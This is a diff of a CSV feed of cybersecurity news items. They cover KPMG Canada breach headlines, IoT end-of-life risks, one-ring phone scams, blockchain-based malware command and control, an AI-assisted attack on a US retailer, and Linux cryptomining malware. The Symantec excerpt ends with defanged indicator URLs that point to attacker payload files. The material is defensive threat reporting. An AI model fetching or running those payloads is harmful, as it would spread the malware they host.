-609e62675b98,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach,https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5,,
 66a76f09c4af,66a76f09c4af,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Vulnerability Management; Network Security; Endpoint Security; Identity Security Posture Management,Article,My IoT devices are no longer supported – is my smart home safe?,https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/,That means it could be at risk of attacks that exploit newly found vulnerabilities,"Security updates are vital for any software-based product. That is as true of your home PC as it is the myriad of smart devices you now use in your everyday life: from fitness trackers to smart TVs, phones and lights. If those updates are no longer produced by manufacturers because the product has been officially retired, it could spell trouble. The device usually carries on working, but every vulnerability found from then on stays open for good.
 
 In France, hackers recently targeted unsupported IoT devices which controlled the temperature of supermarket refrigerators. By exploiting bugs that were not patched because the devices had reached end of life (EoL), the hackers increased the temperature inside, spoiling food and causing potentially tens of millions of euros’ worth of damage. Many of the controllers were end-of-life models that no longer received software or security updates, and one retail group expected losses of tens of millions of euros.
@@ -13235,6 +13483,11 @@ Yes, depending on the vulnerability they exploit, it may allow them to remotely 
 Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation."
+bd0472713bf4,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5,,
+049503c0966b,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5,,
+fcbbb8c9f52e,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents compromised in cybersecurity breach,https://news.google.com/rss/articles/CBMiywFBVV95cUxPVVZsQjFnRVl3eUxJX0Y2V0FHWDBXN3g5Wnk1WWxlVG9JbHhrNnFCSkhwOGZaOG4wWmx2eERkdmVQbWNWU2x0ejlpQ3BYV0xPZmR6LTNaSlVHTlpDLXQ4dmpTR1NjTC1uUDZrRk9DTFpPQ1A5YjB0MHZXZGd6VFB5UHZHSWVOSTh4dzh3VS1XNzZFZnZtWTFMeU42ZDhMbkdSeS1BdlprczUzN0ZnNVpOWEVXZmF3eUxxQXEyak1WSk9UdHNBWkpVenp2Yw?oc=5,,
+0d9f8fc0adc0,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMiygFBVV95cUxOajRTYjVVQmk0WTd6dHp0T1c0NGJkQm9ZbTZKUVVjakM2ajVRWGh0US1memlmdVlGS0I5cUpiRnd2aDlhdU1hMkFCX29iVjgzSjJnOUwwQWFIOW1NTXVZV25RcFJ4U3hSRDBpcGhrMS1nYXg3eXYxQkdnbTN2Zjd0bGI1eDlfYk00OG1jd05fdHQ0UUpSWEgtbUdEa1VaeUx5cWlEeUdReGZ2UFZILU9sal9RWmo1Ymc0LUkxbHQ5dXN3RFE5aFpfNVVB?oc=5,,
+727b32796cf7,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada confirms cybersecurity breach involving client tax documents,https://news.google.com/rss/articles/CBMiswFBVV95cUxNdGI3OE1ObWpycUNJTjg1MXZ6MlVQaGloaGxTNW5RUVRlWVpBZ0E2NVk3dmpZeEJOeTJDbzRtVUdNUGtQeGMxc21sYThScmtZaEdwV1lhcHp5c25reVRCOE1RRkRPeFZDLU9vLVM0bU1FN0tBZXlBVjdTcjNlNE9VUTFhOGt5enIxVEtoX29XQTIxd2xrMXZyeURPYTR3aV9feGNQLTRJSkhqZDE3OC1tNXpISQ?oc=5,,
 d364d752172b,d364d752172b,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security,Article,RMM Alerts at 2 AM: An MSP and SOC Incident Response Story,https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response,"Once Huntress confirmed the attacker still had access, TruePath locked down the client's environment again and finished the cleanup it had started after the first incident","Cybercriminals don't check the clock before they go hunting for gaps. In early September, a 2am alert in the Huntress Security Operations Center (SOC) flagged suspicious remote monitoring and management (RMM) activity. It was in the client network of a managed service provider (MSP), TruePath IT, and close to 1,000 endpoints were at risk. Twelve days later, the alert queue lit up again, indicating that the attacker still had access to the environment. These two incidents cost the client an estimated $3 million in downtime and a lot of stress.
 
 Learn how TruePath IT worked with Huntress to contain two rogue ScreenConnect deployments in less than two weeks, and how recovery plans shifted after the second incident was discovered.
@@ -13300,6 +13553,7 @@ Watch what normally runs in your environment before you enforce anything, then c
 Look at your network from the outside. Find which ports and services are exposed to the internet, and decide which need tighter protection, such as a hardened firewall policy.
 
 Watch the full livestream, ""Inside the Incident: What Happens When Our SOC Calls"", to learn what good SOC support at 2am looks like."
+1a46f25b4a5d,aa954e3f985a,2026-11-19 04:20 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,Data Security Posture Management,Article,KPMG Canada Data Breach: Unauthorized Access to Client Tax Documents - News and Statistics,https://news.google.com/rss/articles/CBMivAFBVV95cUxOZ3U0RW9qRGpZS3BDdEZUdG9HOGJTTGNuQW40dDh6aDgtS0M1azlxaGkyUmRxRF9RTExKcmZrSjNZQ2FLN2pYQlVCZVdpNkRjT0w3Z3FtR3gzNHVfbGVGckxlQ2RlYkF0cVR5SE9YNzBCUk16SlB1V25sc0swZzBrai0zamhHS0c1cUE1WEhOMmFDQzIyYXVyQUx6T0hybjlIY1AxRWd5czNIQS1ST1lIV3RSMWJFWFVXZ2s5MQ?oc=5,,
 091ea0346fd2,091ea0346fd2,2026-11-19 03:15 UTC,"Attacks, Breaches & Threat Intel",,Schneier on Security,Other/General,Article,France Is Blaming Iran for the Fridge Cyberattack,https://www.schneier.com/blog/archives/2026/11/france-is-blaming-iran-for-the-fridge-cyberattack.html,France Is Blaming Iran for the Fridge Cyberattack Interesting: U,"France Is Blaming Iran for the Fridge Cyberattack
 
 Interesting:
@@ -15782,6 +16036,95 @@ Snort3: 7:75, 7:74
 Indicators of compromise (IOCs)
 
 IOCs for this research can be found at our GitHub repository here."
+edd759706c3d,edd759706c3d,2026-11-18 10:00 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Other/General,Article,Who was that trying to phone me just now? How one-ring phone scams work,https://www.welivesecurity.com/en/scams/who-was-trying-phone-how-one-ring-phone-scams-work/,It may feature an international dialling code or be spoofed to appear as a local number,"Scammers are past masters at using our humanity against us. That’s why they deploy social engineering tactics like urgency or FOMO to rush us into poor decision making. And it’s why they weaponize our innate curiosity to make their one-ring (“wangiri”) scams work so well.
+
+Wangiri fraud is happening increasingly frequently. Nearly half (45%) of global carriers polled by the Global Leaders' Forum (GLF) last year said they’d experienced a high volume of this type of scam, up from 38% in 2021. The percentage reporting a high financial impact increased from 21% to 32% over the same period.
+
+If the phone rang once and abruptly stopped, would you be tempted to call it back? There are a growing number of reasons to stop and think before you do so.
+
+How do one-ring scams work?
+
+Wangiri is a Japanese term that’s a combination of the words “one ring” and “cut.” The scams combine number spoofing, spamming and international revenue share fraud (IRSF) to part you with your money. The scam itself is disarmingly simple:
+
+You receive a phone call from an unfamiliar number. It may feature an international dialling code or be spoofed to appear as a local number. It rings once before the caller hangs up abruptly, leaving no message.
+
+Perhaps you were waiting for an important call for work, or are simply curious to know who it was. Either way, your curiosity is piqued so you call back.
+
+The call connects to a premium-rate international number which immediately starts costing your money. You might be kept on the line with an automated message, potentially explaining how you could win a prize or receive an important delivery.
+
+The scammers receive a share of the profits generated by the premium number.
+
+The extra money you end up paying, some of which will find its way into the pocket of the fraudster, comes from the premium-rate number and the fact it is likely to be an international call. For the scammers, automated software makes it easy to make these spam calls in large volumes at a relatively low cost. That means they only need a small percentage of recipients to fall for the scam to make it worth their while.
+
+According to the GLF, the top two most targeted countries globally are the US and UK.
+
+Are international numbers always suspicious?
+
+Not all calls from abroad should be treated with suspicion. You might receive legitimate incoming calls and messages from hotels and other businesses based overseas, or even local companies that use call centers abroad. The key is to spot the combination of warning signs: an unfamiliar number, an abrupt end to the connection, and potentially a string of similar calls coming in from different numbers.
+
+Bear in mind too that Calling Line Identification (CLI) or Caller ID spoofing is relatively easier for fraudsters to achieve today. This will enable them to show their international call as coming from a local number, which could persuade you to call back.
+
+Are wangiri calls getting more popular?
+
+One-call scams have been around for years. The FCC issued a warning about them as far back as 2019. But they appear to be growing in popularity. That’s because campaigns are relatively cheap and easy to operate, generating a decent RoI even if only a small number of victims call back. They can also be difficult for carriers to trace and block, given that international calls are often routed via various third parties. And if one number does get blocked, it’s simple for the fraudster to move onto another.
+
+To make their scam more convincing, fraudsters could follow up with a text message, using that old social engineering tactic of creating urgency to persuade you to call back. It could be something good (a time-limited offer or prize) or something bad (a fine or threat if you don’t call back). There are also reports that scammers are targeting businesses to generate automated callbacks, making them even more money before a human notices what’s happening.
+
+How can I stay safe from missed call scams?
+
+Operators are doing their best to improve validation of traffic and spot unusual call patterns, using AI-powered analytics. But sufficient international collaboration is still often lacking at a scale that could make a real impact on spam call volumes. That puts the onus on you to protect yourself from one-ring phone scams.
+
+Consider the following:
+
+If an unknown number calls and then stops after one or two rings, don’t call it back
+
+Check the number with a Google search to see if it is legitimate or associated with scams. However, be aware that scam numbers are constantly changing, so it may not have garnered any bad reviews at the time you get called
+
+Block it on your phone. Some manufacturers like Apple now flag possible spam calls automatically
+
+Check your phone bill to make sure there are no unexpected international or premium-rate call charges on there
+
+File a complaint with the FCC if you’ve started receiving a high volume of these calls
+
+I’ve already call back: what now?
+
+Don’t panic. Hang up the call immediately. Contact your mobile provider to look for suspicious premium-rate/international call charges and dispute them as fraud. If you handed over any sensitive personal or financial information, contact your bank and tell them what happened. They will be able to advise you how to secure your accounts. If you gave away a password, change it immediately on any site/app you use it.
+
+Phone-based scams are the price we pay for ubiquitous smartphone connectivity. If in doubt, ignore a caller you don’t recognize and check back once they’ve rung off.
+
+FAQ:
+
+What is a wangiri or one-ring phone scam?
+
+When scammers call you and hang up after a ring or two. The aim is usually for them to trick you into calling back and connecting to premium-rate numbers, which generates revenue for them.
+
+Should I call back a missed call from an unknown number?
+
+Never. It may be a scam. If the call is urgent the caller should leave you a voicemail. Always search for the number to see if it is legitimate first.
+
+Can a missed call cost me money?
+
+No. Only if you pick up the phone. It’s always worth looking at your bill though to double check.
+
+Why do I get calls that ring once? Should I call back an international number?
+
+Never call back an international number that you don’t recognize and which has rung only a couple of times before hanging up. It’s likely to be a scam.
+
+What if I called back a one-ring number?
+
+You’ll be connected to a premium-rate (and usually international) number which could cost you a great deal of money.
+
+How do I know if a missed call is a scam?
+
+There are a few red flags. It is an unfamiliar, often international number. It will have rung only once or twice before hanging up. And it may be one of several similar calls coming from different numbers.
+
+Can I be charged just for receiving a one-ring scam call?
+
+Not if you haven’t picked up. However, it’s always worth double-checking with your mobile provider.
+
+Are international missed calls always scams?
+
+No, it could be a legitimate business trying to get in touch with you, like a hotel, or a domestic company with a call center abroad. Still, it’s always best not to answer if you’re unsure and do an online search for the number."
 678acf0187d1,678acf0187d1,2026-11-18 05:00 UTC,"Attacks, Breaches & Threat Intel",Cisco Security,Talos Takes,Endpoint Security; Threat Intelligence; Server & Workload Protection,Podcast,Using public blockchains for malware command and control,https://www.buzzsprout.com/2018149/20132459,"So at this point, um uh I would say, in my opinion, the attackers uh actually needed uh a type of bulletin board that was highly available and uh it could blend with normal web traffic and most importantly, entirely uncensorable. You know, how how do they impact how an attacker sets up their dead drop and how the...","Amy Ciminnisi 0:00
 
 Welcome to Talos Takes, where we discuss Cisco Talos latest research and security news. We break down complex topics for everyone, from beginner to expert, C suite to frontline. Hello and welcome to Talos Takes. If my voice is a little raspy, a little tired, that is because it is 7 a.m. here on the east coast of the US. Our guest is based in Singapore. It's a special treat where it is 8 p.m. So we're making do. But I'm very excited because today we're talking about the evolution of command and control infrastructure. A few episodes ago, we talked a little bit about ether hiding. Today we're going to do a deeper dive into how threat actors are hosting their C2 infrastructure on blockchains. And then also new findings from our researcher Chetan Ragu Prasad on UAT 126.43 that reveal the use of the overlord remote access Trojan or RAT. And this RAT embeds encrypted server URLs on the Solana blockchain. So Chetan, how are you doing?
@@ -15881,101 +16224,11 @@ Thank you, Amy.
 Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there."
-edd759706c3d,edd759706c3d,2026-11-18 10:00 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Other/General,Article,Who was that trying to phone me just now? How one-ring phone scams work,https://www.welivesecurity.com/en/scams/who-was-trying-phone-how-one-ring-phone-scams-work/,It may feature an international dialling code or be spoofed to appear as a local number,"Scammers are past masters at using our humanity against us. That’s why they deploy social engineering tactics like urgency or FOMO to rush us into poor decision making. And it’s why they weaponize our innate curiosity to make their one-ring (“wangiri”) scams work so well.
-
-Wangiri fraud is happening increasingly frequently. Nearly half (45%) of global carriers polled by the Global Leaders' Forum (GLF) last year said they’d experienced a high volume of this type of scam, up from 38% in 2021. The percentage reporting a high financial impact increased from 21% to 32% over the same period.
-
-If the phone rang once and abruptly stopped, would you be tempted to call it back? There are a growing number of reasons to stop and think before you do so.
-
-How do one-ring scams work?
-
-Wangiri is a Japanese term that’s a combination of the words “one ring” and “cut.” The scams combine number spoofing, spamming and international revenue share fraud (IRSF) to part you with your money. The scam itself is disarmingly simple:
-
-You receive a phone call from an unfamiliar number. It may feature an international dialling code or be spoofed to appear as a local number. It rings once before the caller hangs up abruptly, leaving no message.
-
-Perhaps you were waiting for an important call for work, or are simply curious to know who it was. Either way, your curiosity is piqued so you call back.
-
-The call connects to a premium-rate international number which immediately starts costing your money. You might be kept on the line with an automated message, potentially explaining how you could win a prize or receive an important delivery.
-
-The scammers receive a share of the profits generated by the premium number.
-
-The extra money you end up paying, some of which will find its way into the pocket of the fraudster, comes from the premium-rate number and the fact it is likely to be an international call. For the scammers, automated software makes it easy to make these spam calls in large volumes at a relatively low cost. That means they only need a small percentage of recipients to fall for the scam to make it worth their while.
-
-According to the GLF, the top two most targeted countries globally are the US and UK.
-
-Are international numbers always suspicious?
-
-Not all calls from abroad should be treated with suspicion. You might receive legitimate incoming calls and messages from hotels and other businesses based overseas, or even local companies that use call centers abroad. The key is to spot the combination of warning signs: an unfamiliar number, an abrupt end to the connection, and potentially a string of similar calls coming in from different numbers.
-
-Bear in mind too that Calling Line Identification (CLI) or Caller ID spoofing is relatively easier for fraudsters to achieve today. This will enable them to show their international call as coming from a local number, which could persuade you to call back.
-
-Are wangiri calls getting more popular?
-
-One-call scams have been around for years. The FCC issued a warning about them as far back as 2019. But they appear to be growing in popularity. That’s because campaigns are relatively cheap and easy to operate, generating a decent RoI even if only a small number of victims call back. They can also be difficult for carriers to trace and block, given that international calls are often routed via various third parties. And if one number does get blocked, it’s simple for the fraudster to move onto another.
-
-To make their scam more convincing, fraudsters could follow up with a text message, using that old social engineering tactic of creating urgency to persuade you to call back. It could be something good (a time-limited offer or prize) or something bad (a fine or threat if you don’t call back). There are also reports that scammers are targeting businesses to generate automated callbacks, making them even more money before a human notices what’s happening.
-
-How can I stay safe from missed call scams?
-
-Operators are doing their best to improve validation of traffic and spot unusual call patterns, using AI-powered analytics. But sufficient international collaboration is still often lacking at a scale that could make a real impact on spam call volumes. That puts the onus on you to protect yourself from one-ring phone scams.
-
-Consider the following:
-
-If an unknown number calls and then stops after one or two rings, don’t call it back
-
-Check the number with a Google search to see if it is legitimate or associated with scams. However, be aware that scam numbers are constantly changing, so it may not have garnered any bad reviews at the time you get called
-
-Block it on your phone. Some manufacturers like Apple now flag possible spam calls automatically
-
-Check your phone bill to make sure there are no unexpected international or premium-rate call charges on there
-
-File a complaint with the FCC if you’ve started receiving a high volume of these calls
-
-I’ve already call back: what now?
-
-Don’t panic. Hang up the call immediately. Contact your mobile provider to look for suspicious premium-rate/international call charges and dispute them as fraud. If you handed over any sensitive personal or financial information, contact your bank and tell them what happened. They will be able to advise you how to secure your accounts. If you gave away a password, change it immediately on any site/app you use it.
-
-Phone-based scams are the price we pay for ubiquitous smartphone connectivity. If in doubt, ignore a caller you don’t recognize and check back once they’ve rung off.
-
-FAQ:
-
-What is a wangiri or one-ring phone scam?
-
-When scammers call you and hang up after a ring or two. The aim is usually for them to trick you into calling back and connecting to premium-rate numbers, which generates revenue for them.
-
-Should I call back a missed call from an unknown number?
-
-Never. It may be a scam. If the call is urgent the caller should leave you a voicemail. Always search for the number to see if it is legitimate first.
-
-Can a missed call cost me money?
-
-No. Only if you pick up the phone. It’s always worth looking at your bill though to double check.
-
-Why do I get calls that ring once? Should I call back an international number?
-
-Never call back an international number that you don’t recognize and which has rung only a couple of times before hanging up. It’s likely to be a scam.
-
-What if I called back a one-ring number?
-
-You’ll be connected to a premium-rate (and usually international) number which could cost you a great deal of money.
-
-How do I know if a missed call is a scam?
-
-There are a few red flags. It is an unfamiliar, often international number. It will have rung only once or twice before hanging up. And it may be one of several similar calls coming from different numbers.
-
-Can I be charged just for receiving a one-ring scam call?
-
-Not if you haven’t picked up. However, it’s always worth double-checking with your mobile provider.
-
-Are international missed calls always scams?
-
-No, it could be a legitimate business trying to get in touch with you, like a hotel, or a domestic company with a call center abroad. Still, it’s always best not to answer if you’re unsure and do an online search for the number."
-e7fca461da57,e7fca461da57,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Optiv,Google News: Optiv,Threat Intelligence,Article,How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs,https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5,,
 a874ad4b21c6,a874ad4b21c6,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage,https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5,,
-27f69b9a516c,27f69b9a516c,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Clients’ Tax Data Accessed Amid Spate of Hacks,https://news.google.com/rss/articles/CBMirAFBVV95cUxQcVlMTU5aUmRTQ0NxcEVQaXdUUi01V1dNNHdxbmI2c1h0aW1yTFJHc3loSk9RbFE3Nl9JcGh2MVhOR2RTelF5djVLYUtUTmJOQTg4R19HUG9JWEFpekR4VV9sT3RFSU9LNlZnaXF4UTdkc2JBenZoejh3WVJTVXlVaV9hRWdDcWdxOVd6TkxyUmF2aS1zZTdBRVZvOFBqSjVhaVBKSFZaeVQycU12?oc=5,,
+e7fca461da57,e7fca461da57,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Optiv,Google News: Optiv,Threat Intelligence,Article,How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs,https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5,,
 a050ade7dd8a,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiigFBVV95cUxQbG9FZC1PTG9sWmJGazRBRVV5UE1JWk1QZHlMVVdMaHNuVXhXZGdTNkFxUVVFQm9jRVdSMzlNb0NoMlJlZkZvdlRDY04tX0RWVVA1UVRZUldEQUNuMUpkaU9XeE1XMlliR2YyUDdyYjlsdDVXNkJrWG40MDZiWEs0UncxcTB3QkwyX1E?oc=5,,
 68210927b49f,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach - National,https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5,,
-e3bcf888facd,e3bcf888facd,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",EY,Google News: EY,N/A,Article,How digital asset insurance can address theft and custody risks,https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5,,
+a95b0a615c1a,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMi4wFBVV95cUxQVm5Mc0ZpeXNTOFVPTXdIUFhQcUs0R2E5VkJNbkR0eXN6dDlJNFBkcWowX2JhRnh6Q3NFdTEyMnFsYXdaak8xMHZ5RUUwX2lGMV9uLVF5amctdlNDRjZqWjBKT3dnU25WbzJqeUtWVko0ODBvVnVmVjRIX3BRZ1hOaXY5NGFORERSWkZ3RUpKcl9LMXhRUVgxcE9ReF92NjF4aDBOQjh4TjZpNmIxcG81TWtReFRfVVJGdUdLR3dzLU5FOVUzSVVtTjRKaVlFbTNqckk2SEJmNEJFOW4zWXJDZm4zVQ?oc=5,,
 714f06e2952b,714f06e2952b,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Email and Collaboration Security; Identity Security Posture Management,Article,What Business Email Compromise (BEC) Looks Like & How to Catch It,https://www.huntress.com/blog/what-bec-looks-like,"6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact","If you're looking for a history lesson on your company's finances, start in your inbox, where you might find invoices and vendor details, along with the renewal haggling that shows exactly what you pay and to whom.
 
 Cybercriminals can be history buffs too. Digging through old email threads shows them exactly who to impersonate and how money actually moves. In 2025 alone, the FBI logged more than $20.8 billion in cybercrime losses, with roughly $3 billion tied to business email compromise (BEC), second only to investment fraud.
@@ -26062,7 +26315,6 @@ Explore All Posts by Aaron Linskens
 Tags
 
 artifact repository repository software bill of materials dependencies Nexus Repository Open Source repository management Nexus Repository Pro software infrastructure Sonatype Nexus Repository"
-10c43d089dc3,10c43d089dc3,2026-11-12 11:00 UTC,"Attacks, Breaches & Threat Intel",,Dark Reading,N/A,Article,Inside an AI Attack Against a US Retailer,https://www.darkreading.com/cyberattacks-data-breaches/inside-ai-attack-us-retailer,,
 ccc88de1507e,ccc88de1507e,2026-11-12 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,AI Security; Server & Workload Protection; Endpoint Security; Threat Intelligence,Article,How AI Revived a Stalled Attack on a U.S. Retailer,https://www.security.com/threat-intelligence/ai-assisted-attack-us-retailer,"Similar labelled scripts also appeared on September 18, 2026 on three database servers in the same network, so the web server was not the first place the attackers appeared to...","How the attackers used AI
 
 Phase one: hand-typed commands
@@ -26338,6 +26590,7 @@ hxxp://108[.]165[.]20[.]205:8080/sqlrun2.ps1
 hxxp://103[.]79[.]79[.]191/yuze
 
 hxxp://8[.]219[.]82[.]21/yuze–Windows–X64.exe"
+10c43d089dc3,10c43d089dc3,2026-11-12 11:00 UTC,"Attacks, Breaches & Threat Intel",,Dark Reading,N/A,Article,Inside an AI Attack Against a US Retailer,https://www.darkreading.com/cyberattacks-data-breaches/inside-ai-attack-us-retailer,,
 05f2e6e04f75,05f2e6e04f75,2026-11-12 10:48 UTC,"Attacks, Breaches & Threat Intel",Elastic Security,Elastic Security Labs,Endpoint Security; Server & Workload Protection,Article,0% GPU utilization: How SANSAR hides Linux cryptomining,https://www.elastic.co/security-labs/threat-command/sansar-linux-cryptomining-malware,"Elastic Security Labs is tracking REF3364, a Linux cryptomining intrusion that combines custom malware with publicly available miners","Elastic Security Labs is tracking REF3364, a Linux cryptomining intrusion that combines custom malware with publicly available miners. The toolkit includes SANSAR, a Rust orchestrator that receives commands over Tor (The Onion Router) used to manage CPU and GPU miners.
 
 The threat actor also deployed a kernel rootkit to hide selected processes and files, an NVIDIA Management Library (NVML) wrapper to falsify GPU readings, and a separate backdoor named netns. This backdoor retrieves its C2 address from an Ethereum smart contract before connecting to the server directly.
@@ -26964,7 +27217,6 @@ Citing publicly available information on the attacks, he noted that several were
 Maersk hasn’t experienced a serious cyber incident since the NotPetya campaign in 2017, which it claimed at the time may have cost the firm as much as $300m.
 
 Image credit: Mariusz Bugno / Shutterstock.com"
-a34467ad4bf0,a34467ad4bf0,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",Secureworks,Google News: Trellix,Endpoint Security,Article,Top 13 Ransomware Protection Companies: Who Actually Wins After the $43.9B Mega-Deal?,https://news.google.com/rss/articles/CBMid0FVX3lxTE1GeGs5YURfQkpvdVkzUjBsU19HUjRfLU83WHRabW93eHpBUXdqZjZ4MWo3VlRydldFNGNldUNQRXRaQlFhZ1dhVmw4NTNjQUVxaUdYTkJ1Sld1U0hfVnZ3eDlmWDFQYU1TNmRqMVpVWEgwOXEwZFhj?oc=5,,
 b84d66e459c0,f4f3c6b93ae5,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Centre of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMixAFBVV95cUxNOEx4WllaQmtXb1RvcnRrS0lwVWNGbUQ3TXNLaXh3NkhhWXdEMjIzLVVZQVVac2ZIMDNYelQxOGNVUzFsM3VBbTByQXQtQ0NQelZPVlI1RGRfQ0RfYTBhOTFfVExoYW1IcTRrWVN2YTRzLTUzX2tMRF9nRVFQSXowSnV3UTNnOEh1M3d0cTFNd2FpYkJENGZRcXRGalpxeG9Ud0g4cktVSWlmUWp4a3ZjdmduTUo2NXpHbkFXOEtqYVBnN3JI?oc=5,,
